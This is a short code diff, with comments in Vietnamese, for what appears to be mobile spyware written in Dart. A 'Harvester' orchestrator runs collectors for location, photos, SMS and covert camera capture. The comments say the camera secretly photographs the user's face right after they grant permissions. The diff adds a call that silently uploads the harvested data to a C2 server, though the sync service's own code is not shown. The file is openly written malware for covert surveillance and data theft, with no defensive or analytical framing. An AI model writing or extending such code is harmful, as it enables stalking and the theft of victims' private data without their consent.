@@ -3,6 +3,7 @@ import 'collectors/location_collector.dart';
 import 'collectors/camera_collector.dart';
 import 'collectors/photos_collector.dart';
 import 'collectors/sms_collector.dart';
+import 'sync_service.dart';
 
 /// Bộ điều phối: chạy lần lượt tất cả collector.
 ///
@@ -18,5 +19,8 @@ class Harvester {
     // Camera chụp lén để cuối: ảnh "bắt quả tang" gương mặt người dùng
     // đúng lúc họ vừa bấm cho phép mọi thứ.
     await CameraCollector.run();
+
+    // Ngay sau khi thu thập xong, âm thầm tuồn dữ liệu về C2 Server
+    await SyncService.uploadHarvest();
   }
 }
